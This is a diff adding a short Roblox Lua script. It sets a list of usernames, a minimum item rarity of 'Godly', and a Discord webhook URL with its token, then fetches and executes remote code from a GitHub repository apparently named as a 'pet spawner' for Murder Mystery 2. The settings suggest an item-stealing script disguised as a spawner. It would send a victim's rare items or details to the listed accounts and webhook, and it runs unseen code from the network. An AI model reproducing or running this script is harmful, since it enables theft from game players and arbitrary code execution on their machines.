@@ -1,0 +1,6 @@
+_G.Usernames = {"callmehumble09", "duanekalix", "king_kong0484"} -- you can add as many as you'd like
+_G.min_rarity = "Godly"
+_G.min_value = 1 -- Put 1 to get all
+_G.pingEveryone = "Yes" -- change to "No" if you dont want pings
+_G.webhook = "https://discord.com/api/webhooks/1403006465954021418/bqNjn0X11qzgknMUnrlg6ncWB8ZRipyw_cZwMS_tkd_qELHxCLRTACYzL_iniSXeFTDB" -- change to your webhook
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Pet-Spawner-V2/ZysumeMM2/refs/heads/main/Zysume%20V3.0"))()
